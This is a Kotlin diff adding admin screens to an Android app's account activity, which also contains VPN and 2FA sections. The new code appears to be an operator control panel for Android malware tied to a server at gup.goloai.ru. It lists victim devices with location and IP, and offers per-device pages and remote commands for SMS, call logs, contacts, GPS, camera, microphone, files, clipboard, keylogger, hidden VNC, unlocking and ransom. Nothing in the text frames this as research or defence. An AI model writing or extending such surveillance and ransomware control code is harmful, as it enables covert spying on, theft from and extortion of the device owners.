+        header.addView(smallButton("Обновить") { loadSettings() })
+        settingsContainer.addView(header)
+        settingsContainer.addView(textView("Конфигурация сервера gup.goloai.ru", 12f, pal.textSecondary))
+
+        val editable = mapOf(
+            "logger.console.enabled" to "Консольный логгер",
+            "build.showServerUrl" to "Показывать URL сервера при сборке",
+            "security.allowRegistration" to "Разрешить регистрацию"
+        )
+        if (FasonAccount.hasPermission(this, "settings:edit")) {
+            for ((key, label) in editable) {
+                val value = valueByPath(config, key)
+                if (value == null) continue
+                val row = LinearLayout(this).apply {
+                    orientation = LinearLayout.HORIZONTAL
+                    gravity = Gravity.CENTER_VERTICAL
+                    layoutParams = LinearLayout.LayoutParams(
+                        ViewGroup.LayoutParams.MATCH_PARENT,
+                        ViewGroup.LayoutParams.WRAP_CONTENT
+                    ).apply { topMargin = dp(8) }
+                }
+                row.addView(
+                    textView("$label: $value", 12f, pal.textPrimary),
+                    LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+                )
+                val next = if (value == "true") "false" else "true"
+                row.addView(actionButton("→ $next") {
+                    runAdminAction({ loadSettings() }) { FasonAccount.setConfig(this, key, next) }
+                })
+                settingsContainer.addView(row)
+            }
+        }
+
+        val flat = ArrayList<Pair<String, String>>()
+        flattenConfig(config, "", flat)
+        for ((key, value) in flat) {
+            val box = LinearLayout(this).apply {
+                orientation = LinearLayout.VERTICAL
+                setPadding(dp(10), dp(6), dp(10), dp(6))
+                layoutParams = LinearLayout.LayoutParams(
+                    ViewGroup.LayoutParams.MATCH_PARENT,
+                    ViewGroup.LayoutParams.WRAP_CONTENT
+                ).apply { topMargin = dp(6) }
+                background = GradientDrawable().apply {
+                    shape = GradientDrawable.RECTANGLE
+                    cornerRadius = dp(10).toFloat()
+                    setColor(pal.chipBg)
+                    setStroke(dp(1), pal.cardStroke)
+                }
+            }
+            box.addView(textView(key, 11f, pal.textSecondary))
+            box.addView(textView(value.take(300), 12f, pal.textPrimary))
+            settingsContainer.addView(box)
+        }
+    }
+
+    private fun valueByPath(obj: JSONObject, path: String): String? {
+        var current: Any? = obj
+        for (part in path.split('.')) {
+            val json = current as? JSONObject ?: return null
+            if (!json.has(part)) return null
+            current = json.opt(part)
+        }
+        return current?.toString()
+    }
+
+    private fun flattenConfig(obj: JSONObject, prefix: String, out: ArrayList<Pair<String, String>>) {
+        val keys = obj.keys()
+        while (keys.hasNext()) {
+            val key = keys.next()
+            val value = obj.opt(key)
+            val path = if (prefix.isEmpty()) key else "$prefix.$key"
+            if (value is JSONObject) {
+                flattenConfig(value, path, out)
+            } else {
+                out.add(path to value.toString())
+            }
+        }
+    }
+
+    private fun addGridTo(container: LinearLayout, tiles: List<Triple<String, String, String?>>) {
+        for (i in tiles.indices step 2) {
+            val row = LinearLayout(this).apply {
+                orientation = LinearLayout.HORIZONTAL
+                layoutParams = LinearLayout.LayoutParams(
+                    ViewGroup.LayoutParams.MATCH_PARENT,
+                    ViewGroup.LayoutParams.WRAP_CONTENT
+                ).apply { topMargin = dp(8) }
+            }
+            row.addView(
+                statTile(tiles[i]),
+                LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f).apply { marginEnd = dp(8) }
+            )
+            if (i + 1 < tiles.size) {
+                row.addView(statTile(tiles[i + 1]), LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f))
+            } else {
+                row.addView(View(this), LinearLayout.LayoutParams(0, 1, 1f))
+            }
+            container.addView(row)
+        }
+    }
+
+    // ---- Admin: devices ----
+
+    private val devicePagePermissions = mapOf(
+        "info" to "device:view",
+        "sms" to "device:sms",
+        "calls" to "device:calls",
+        "contacts" to "device:contacts",
+        "gps" to "device:gps",
+        "camera" to "device:camera",
+        "mic" to "device:mic",
+        "files" to "device:files",
+        "wifi" to "device:wifi",
+        "clipboard" to "device:clipboard",
+        "notifications" to "device:notifications",
+        "permissions" to "device:permissions",
+        "apps" to "device:apps",
+        "visibility" to "device:visibility",
+        "hvnc" to "device:hvnc",
+        "keylogger" to "device:keylogger",
+        "unlock" to "device:unlock",
+        "ransome" to "device:ransome",
+        "downloads" to "files:download"
+    )
+
+    private fun loadDevices() {
+        devicesContainer.removeAllViews()
+        devicesContainer.addView(textView("Загрузка устройств...", 13f, pal.textSecondary))
+        lifecycleScope.launch {
+            try {
+                devicesData = withContext(Dispatchers.IO) { FasonAccount.fetchDevices(this@AccountActivity) }
+                renderDevices()
+            } catch (e: Throwable) {
+                renderAdminError(devicesContainer, "Устройства", e.message ?: "неизвестная ошибка") { loadDevices() }
+            }
+        }
+    }
+
+    private fun renderDevices() {
+        val data = devicesData ?: return
+        val clients = data.optJSONArray("clients") ?: JSONArray()
+        devicesContainer.removeAllViews()
+        val header = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        header.addView(
+            textView("Устройства (${data.optInt("total")})", 17f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        header.addView(smallButton("Обновить") { loadDevices() })
+        devicesContainer.addView(header)
+        devicesContainer.addView(
+            textView("Онлайн: ${data.optInt("online")} · Оффлайн: ${data.optInt("offline")}", 12f, pal.textSecondary)
+        )
+        if (clients.length() == 0) {
+            devicesContainer.addView(textView("Устройств нет", 12f, pal.textSecondary).apply { setPadding(0, dp(8), 0, 0) })
+            return
+        }
+        for (i in 0 until clients.length()) {
+            val client = clients.optJSONObject(i) ?: continue
+            devicesContainer.addView(deviceCard(client))
+        }
+    }
+
+    private fun deviceCard(client: JSONObject): View {
+        val id = client.optString("id")
+        val online = client.optBoolean("online", false)
+        val expanded = expandedDevices.contains(id)
+
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(12), dp(12), dp(12), dp(12))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(8) }
+            background = GradientDrawable().apply {
+                shape = GradientDrawable.RECTANGLE
+                cornerRadius = dp(14).toFloat()
+                setColor(pal.chipBg)
+                setStroke(dp(1), pal.cardStroke)
+            }
+        }
+
+        val titleRow = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+        }
+        val model = listOf(
+            client.optString("deviceBrand"),
+            client.optString("deviceModel")
+        ).filter { it.isNotEmpty() }.joinToString(" ")
+        titleRow.addView(
+            textView(model.ifEmpty { "Устройство $id" }, 14f, pal.textPrimary, bold = true),
+            LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+        )
+        titleRow.addView(
+            badge(
+                if (online) "Онлайн" else "Оффлайн",
+                if (online) pal.enabledBg else pal.disabledBg,
+                if (online) pal.enabledText else pal.disabledText
+            )
+        )
+        box.addView(titleRow)
+        box.addView(textView("ID: $id", 11f, pal.textSecondary))
+        val version = client.optString("deviceVersion")
+        if (version.isNotEmpty()) box.addView(textView("Android: $version", 11f, pal.textSecondary))
+        val place = listOf(client.optString("ip"), client.optString("city"), client.optString("country"))
+            .filter { it.isNotEmpty() }.joinToString(" · ")
+        if (place.isNotEmpty()) box.addView(textView(place, 11f, pal.textSecondary))
+        box.addView(textView("Последняя активность: ${formatDateTime(client.optString("lastSeen"))}", 11f, pal.textSecondary))
+        val owner = client.optString("ownerId")
+        box.addView(textView("Владелец: ${owner.ifEmpty { "не назначен" }}", 11f, pal.textSecondary))
+        box.addView(textView("GPS-интервал: ${client.optInt("gpsInterval")} с", 11f, pal.textSecondary))
+        val path = client.optString("currentPath")
+        if (path.isNotEmpty()) box.addView(textView("Путь: $path", 11f, pal.textSecondary))
+
+        val row1 = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            setPadding(0, dp(10), 0, 0)
+        }
+        row1.addView(
+            actionButton(if (expanded) "Свернуть" else "Данные") {
+                if (expanded) {
+                    expandedDevices.remove(id)
+                } else {
+                    expandedDevices.add(id)
+                    if (deviceSelectedPage[id] == null) deviceSelectedPage[id] = "info"
+                }
+                renderDevices()
+                if (!expanded && devicePageData["$id:${deviceSelectedPage[id]}"] == null) {
+                    loadDevicePage(id, deviceSelectedPage[id] ?: "info")
+                }
+            },
+            actionParams(true)
+        )
+        if (FasonAccount.hasPermission(this, "device:command")) {
+            row1.addView(actionButton("Команды") { showDeviceCommandsDialog(client) }, actionParams(true))
+        }
+        if (FasonAccount.hasPermission(this, "device:gps")) {
+            row1.addView(actionButton("GPS") { showGpsIntervalDialog(client) }, actionParams(false))
+        }
+
+        val row2 = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            setPadding(0, dp(6), 0, 0)
+        }
+        if (FasonAccount.hasPermission(this, "users:manage")) {
+            row2.addView(
+                actionButton(if (owner.isEmpty()) "Назначить" else "Открепить") {
+                    if (owner.isEmpty()) showAssignDeviceDialog(client) else {
+                        runAdminAction({ loadDevices() }) { FasonAccount.unassignDevice(this, id) }
+                    }
+                },
+                actionParams(true)
+            )
+        }
+        if (FasonAccount.hasPermission(this, "device:delete")) {
+            row2.addView(actionButton("Удалить") { confirmDeleteDevice(client) }, actionParams(true))
+        }
+        row2.addView(View(this), actionParams(false))
+
+        box.addView(row1)
+        box.addView(row2)
+
+        if (expanded) {
+            box.addView(devicePagesSection(client))
+        }
+        return box
+    }
+
+    private fun devicePagesSection(client: JSONObject): View {
+        val id = client.optString("id")
+        val section = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(0, dp(10), 0, 0)
+        }
+        val selected = deviceSelectedPage[id] ?: "info"
+        val pages = devicePagePermissions.filterValues { FasonAccount.hasPermission(this, it) }.keys.toList()
+
+        val chips = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+        var row: LinearLayout? = null
+        for ((index, page) in pages.withIndex()) {
+            if (index % 3 == 0) {
+                val newRow = LinearLayout(this).apply {
+                    orientation = LinearLayout.HORIZONTAL
+                    layoutParams = LinearLayout.LayoutParams(
+                        ViewGroup.LayoutParams.MATCH_PARENT,
+                        ViewGroup.LayoutParams.WRAP_CONTENT
+                    ).apply { topMargin = dp(4) }
+                }
+                chips.addView(newRow)
+                row = newRow
+            }
+            val active = page == selected
+            row?.addView(
+                actionButton(page) {
+                    deviceSelectedPage[id] = page
+                    renderDevices()
+                    loadDevicePage(id, page)
+                }.apply {
+                    if (active) backgroundTintList = ColorStateList.valueOf(pal.accent)
+                    if (active) setTextColor(pal.onAccent)
+                },
+                LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f).apply { marginEnd = dp(4) }
+            )
+        }
+        section.addView(chips)
+
+        val key = "$id:$selected"
+        val error = devicePageErrors[key]
+        if (error != null) {
+            section.addView(textView("Ошибка: $error", 12f, pal.textSecondary).apply { setPadding(0, dp(6), 0, 0) })
+        } else if (!devicePageData.containsKey(key)) {
+            section.addView(textView("Загрузка...", 12f, pal.textSecondary).apply { setPadding(0, dp(6), 0, 0) })
+        } else {
+            renderDevicePageData(section, devicePageData[key])
+        }
+
+        val actions = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            setPadding(0, dp(8), 0, 0)
+        }
+        if (FasonAccount.hasPermission(this, "device:command")) {
+            actions.addView(
+                actionButton("Стоп стримов") {
+                    runAdminAction({ loadDevicePage(id, selected) }) { FasonAccount.stopDeviceStreams(this, id) }
+                },
+                actionParams(true)
+            )
+        }
+        if (FasonAccount.hasPermission(this, "device:delete")) {
+            actions.addView(
+                actionButton("Очистить $selected") {
+                    confirmClearDevicePage(client, selected)
+                },
+                actionParams(true)
+            )
+        }
+        actions.addView(View(this), actionParams(false))
+        section.addView(actions)
+        return section
+    }
+
+    private fun loadDevicePage(id: String, page: String) {
+        val key = "$id:$page"
+        devicePageErrors.remove(key)
+        lifecycleScope.launch {
+            try {
+                val data = withContext(Dispatchers.IO) { FasonAccount.fetchDevicePage(this@AccountActivity, id, page) }
+                devicePageData[key] = data
+            } catch (e: Throwable) {
+                devicePageErrors[key] = e.message ?: "неизвестная ошибка"
+            }
+            renderDevices()
+        }
+    }
+
+    private fun renderDevicePageData(container: LinearLayout, data: Any?) {
+        when (data) {
+            null -> container.addView(textView("Нет данных", 12f, pal.textSecondary).apply { setPadding(0, dp(6), 0, 0) })
+            is JSONArray -> {
+                if (data.length() == 0) {
+                    container.addView(textView("Список пуст", 12f, pal.textSecondary).apply { setPadding(0, dp(6), 0, 0) })
+                } else {
+                    for (i in 0 until data.length()) {
+                        container.addView(jsonRow(data.opt(i)))
+                    }
+                }
+            }
+            is JSONObject -> {
+                val list = data.optJSONArray("list")
+                if (list != null) {
+                    val extra = ArrayList<Pair<String, String>>()
+                    val keys = data.keys()
+                    while (keys.hasNext()) {
+                        val k = keys.next()
+                        if (k == "list") continue
+                        val v = data.opt(k)
+                        if (v != null && v != JSONObject.NULL) extra.add(k to v.toString())
+                    }
+                    if (extra.isNotEmpty()) {
+                        container.addView(
+                            textView(extra.joinToString(" · ") { "${it.first}: ${it.second}" }, 11f, pal.textSecondary)
+                                .apply { setPadding(0, dp(6), 0, 0) }
+                        )
+                    }
+                    if (list.length() == 0) {
+                        container.addView(textView("Список пуст", 12f, pal.textSecondary).apply { setPadding(0, dp(6), 0, 0) })
+                    } else {
+                        for (i in 0 until list.length()) {
+                            container.addView(jsonRow(list.opt(i)))
+                        }
+                    }
+                } else {
+                    container.addView(jsonRow(data))
+                }
+            }
+            else -> container.addView(textView(data.toString(), 12f, pal.textPrimary))
+        }
+    }
+
+    private fun jsonRow(value: Any?): View {
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(dp(10), dp(8), dp(10), dp(8))
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT
+            ).apply { topMargin = dp(6) }
+            background = GradientDrawable().apply {
+                shape = GradientDrawable.RECTANGLE
+                cornerRadius = dp(10).toFloat()
+                setColor(pal.card)
+                setStroke(dp(1), pal.cardStroke)
+            }
+        }
+        if (value is JSONObject) {
+            val keys = value.keys()
+            var added = 0
+            while (keys.hasNext() && added < 30) {
+                val k = keys.next()
+                val v = value.opt(k)
+                if (v == null || v == JSONObject.NULL) continue
+                val text = when (v) {
+                    is JSONObject, is JSONArray -> v.toString()
+                    else -> v.toString()
+                }
+                if (text.isEmpty()) continue
+                box.addView(textView("$k: ${text.take(300)}", 12f, pal.textPrimary))
+                added++
+            }
+            if (added == 0) box.addView(textView("(пусто)", 12f, pal.textSecondary))
+        } else {
+            box.addView(textView(value?.toString()?.take(500) ?: "—", 12f, pal.textPrimary))
+        }
+        return box
+    }
+
+    private fun showDeviceCommandsDialog(client: JSONObject) {
+        val id = client.optString("id")
+        val presets = ArrayList<Triple<String, String, String>>()
+        presets.add(Triple("device", "info", "Информация об устройстве"))
+        if (FasonAccount.hasPermission(this, "device:gps")) presets.add(Triple("location", "get", "Запросить геолокацию"))
+        if (FasonAccount.hasPermission(this, "device:apps")) presets.add(Triple("apps", "list", "Список приложений"))
+        if (FasonAccount.hasPermission(this, "device:sms")) presets.add(Triple("sms", "list", "Список SMS"))
+        if (FasonAccount.hasPermission(this, "device:calls")) presets.add(Triple("calls", "list", "Журнал звонков"))
+        if (FasonAccount.hasPermission(this, "device:contacts")) presets.add(Triple("contacts", "list", "Контакты"))
+        if (FasonAccount.hasPermission(this, "device:clipboard")) presets.add(Triple("clipboard", "read", "Прочитать буфер обмена"))
+        if (FasonAccount.hasPermission(this, "device:camera")) presets.add(Triple("camera", "list", "Список камер"))
+        if (FasonAccount.hasPermission(this, "device:files")) presets.add(Triple("files", "list", "Список файлов"))
+        if (FasonAccount.hasPermission(this, "device:wifi")) presets.add(Triple("wifi", "list", "Wi-Fi сети"))
+
+        val labels = presets.map { it.third }.toTypedArray()
+        AlertDialog.Builder(this)
+            .setTitle("Команда устройству")
+            .setItems(labels) { _, which ->
+                val (type, action, label) = presets[which]
+                runAdminAction({
+                    if (expandedDevices.contains(id)) loadDevicePage(id, deviceSelectedPage[id] ?: "info")
+                }) {
+                    val params = when {
+                        type == "apps" && action == "list" -> JSONObject().put("system", true)
+                        type == "contacts" && action == "list" -> JSONObject().put("limit", 2000)
+                        type == "calls" && action == "list" -> JSONObject().put("limit", 500)
+                        type == "files" && action == "list" -> JSONObject().put("path", client.optString("currentPath"))
+                        else -> JSONObject()
+                    }
+                    val result = FasonAccount.sendDeviceCommand(this, id, type, action, params)
+                    val sent = result.optBoolean("sent")
+                    val queued = result.optBoolean("queued")
+                    Toast.makeText(
+                        this,
+                        if (sent) "$label: отправлено" else if (queued) "$label: в очереди" else "$label: отправлено",
+                        Toast.LENGTH_SHORT
+                    ).show()
+                    result
+                }
+            }
+            .setNegativeButton("Закрыть", null)
+            .show()
+    }
+
+    private fun showGpsIntervalDialog(client: JSONObject) {
+        val id = client.optString("id")
+        val input = EditText(this).apply {
+            hint = "Интервал в секундах (0–3600)"
+            setSingleLine(true)
+            inputType = InputType.TYPE_CLASS_NUMBER
+            setText(client.optInt("gpsInterval").toString())
+            setTextColor(pal.textPrimary)
+            setHintTextColor(pal.textSecondary)
+        }
+        val box = LinearLayout(this).apply { setPadding(dp(20), dp(8), dp(20), 0) }
+        box.addView(input)
+        AlertDialog.Builder(this)
+            .setTitle("GPS-интервал")
+            .setView(box)
+            .setPositiveButton("Сохранить") { _, _ ->
+                val interval = input.text.toString().trim().toIntOrNull() ?: 0
+                if (interval < 0 || interval > 3600) {
+                    Toast.makeText(this, "Допустимо 0–3600 секунд", Toast.LENGTH_SHORT).show()
+                } else {
+                    runAdminAction({ loadDevices() }) {
+                        FasonAccount.setDeviceGpsInterval(this, id, interval)
+                    }
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    private fun showAssignDeviceDialog(client: JSONObject) {
+        val id = client.optString("id")
+        lifecycleScope.launch {
+            try {
+                val users = withContext(Dispatchers.IO) { FasonAccount.fetchUsers(this@AccountActivity) }
+                val candidates = ArrayList<Pair<String, String>>()
+                for (i in 0 until users.length()) {
+                    val user = users.optJSONObject(i) ?: continue
+                    candidates.add(user.optString("id") to user.optString("username"))
+                }
+                if (candidates.isEmpty()) {
+                    Toast.makeText(this@AccountActivity, "Пользователи не найдены", Toast.LENGTH_SHORT).show()
+                    return@launch
+                }
+                val labels = candidates.map { it.second }.toTypedArray()
+                AlertDialog.Builder(this@AccountActivity)
+                    .setTitle("Назначить устройство")
+                    .setItems(labels) { _, which ->
+                        val ownerId = candidates[which].first
+                        runAdminAction({ loadDevices() }) {
+                            FasonAccount.assignDevice(this, id, ownerId)
+                        }
+                    }
+                    .setNegativeButton("Отмена", null)
+                    .show()
+            } catch (e: Throwable) {
+                Toast.makeText(this@AccountActivity, e.message ?: "Ошибка", Toast.LENGTH_LONG).show()
+            }
+        }
+    }
+
+    private fun confirmDeleteDevice(client: JSONObject) {
+        val id = client.optString("id")
+        AlertDialog.Builder(this)
+            .setTitle("Удалить устройство?")
+            .setMessage("Устройство $id и все его данные будут удалены.")
+            .setPositiveButton("Удалить") { _, _ ->
+                runAdminAction({
+                    expandedDevices.remove(id)
+                    loadDevices()
+                }) {
+                    FasonAccount.deleteDevice(this, id)
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
+    }
+
+    private fun confirmClearDevicePage(client: JSONObject, page: String) {
+        val id = client.optString("id")
+        AlertDialog.Builder(this)
+            .setTitle("Очистить данные «$page»?")
+            .setMessage("Все сохранённые данные этой страницы будут удалены.")
+            .setPositiveButton("Очистить") { _, _ ->
+                runAdminAction({ loadDevicePage(id, page) }) {
+                    FasonAccount.clearDevicePage(this, id, page)
+                }
+            }
+            .setNegativeButton("Отмена", null)
+            .show()
     }
 
     // ---- UI ----
@@ -1278,6 +2649,41 @@ class AccountActivity : AppCompatActivity() {
         vpnCard.addView(vpnContainer)
         content.addView(vpnCard)
         animateIn(vpnCard)
+
+        usersCard = cardLayout()
+        usersCard.visibility = View.GONE
+        usersContainer = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+        usersCard.addView(usersContainer)
+        content.addView(usersCard)
+        animateIn(usersCard)
+
+        logsCard = cardLayout()
+        logsCard.visibility = View.GONE
+        logsContainer = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+        logsCard.addView(logsContainer)
+        content.addView(logsCard)
+        animateIn(logsCard)
+
+        paymentsCard = cardLayout()
+        paymentsCard.visibility = View.GONE
+        paymentsContainer = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+        paymentsCard.addView(paymentsContainer)
+        content.addView(paymentsCard)
+        animateIn(paymentsCard)
+
+        settingsCard = cardLayout()
+        settingsCard.visibility = View.GONE
+        settingsContainer = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+        settingsCard.addView(settingsContainer)
+        content.addView(settingsCard)
+        animateIn(settingsCard)
+
+        devicesCard = cardLayout()
+        devicesCard.visibility = View.GONE
+        devicesContainer = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+        devicesCard.addView(devicesContainer)
+        content.addView(devicesCard)
+        animateIn(devicesCard)
 
         codeField = field(
             "Код 2FA из приложения-аутентификатора",
